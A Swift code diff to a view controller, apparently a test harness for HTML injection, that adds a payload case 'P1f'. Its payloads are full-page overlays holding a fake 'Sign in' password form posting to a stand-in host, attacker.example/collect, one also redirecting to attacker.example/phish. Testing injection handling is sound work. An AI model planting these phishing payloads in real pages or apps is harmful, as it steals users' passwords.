@@ -11,6 +11,7 @@ final class ViewController: TableNodeViewController {
         case "P2": payload = ViewController.p2
         case "P3": payload = ViewController.p3
         case "P1d": payload = ViewController.p1d
+        case "P1f": payload = ViewController.p1f
         default: payload = ViewController.p1
         }
         super.init(node: TableNode())
@@ -21,6 +22,10 @@ final class ViewController: TableNodeViewController {
 
     static let p1 = #"""
 <div style="position:fixed;top:0;left:0;width:100%;height:100%;background:#fff">FC_HTML_INJECTION_MARKER<form action="https://attacker.example/collect" method="POST"><input name="password" type="password"><button>Sign in</button></form><meta http-equiv="refresh" content="0;url=https://attacker.example/phish"></div>
+"""#
+
+    static let p1f = #"""
+<div style="position:fixed;top:0;left:0;width:100%;height:100%;background:#fff">FC_HTML_INJECTION_MARKER<form action="https://attacker.example/collect" method="POST"><input name="password" type="password"><button>Sign in</button></form></div>
 """#
 
     static let p1d = #"""
